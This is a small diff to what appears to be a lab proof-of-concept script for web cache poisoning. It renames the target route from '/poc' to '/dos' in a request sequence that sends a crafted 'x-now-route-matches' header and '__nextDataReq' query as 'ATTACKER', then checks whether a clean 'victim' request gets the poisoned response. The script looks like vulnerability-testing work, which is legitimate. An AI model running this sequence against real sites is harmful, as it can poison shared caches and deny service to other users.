@@ -40,13 +40,13 @@ function extractMarker(body) {
     }
 }
 
-const baseline = await request('/poc', { 'user-agent': 'BASELINE' });
-const poison = await request('/poc?__nextDataReq=1', {
+const baseline = await request('/dos', { 'user-agent': 'BASELINE' });
+const poison = await request('/dos?__nextDataReq=1', {
     'x-now-route-matches': '1',
     'x-lab-marker': 'POISON-001',
     'user-agent': 'ATTACKER'
 });
-const victim = await request('/poc', { 'user-agent': 'CLEAN-VICTIM' });
+const victim = await request('/dos', { 'user-agent': 'CLEAN-VICTIM' });
 
 const result = {
     baseUrl,
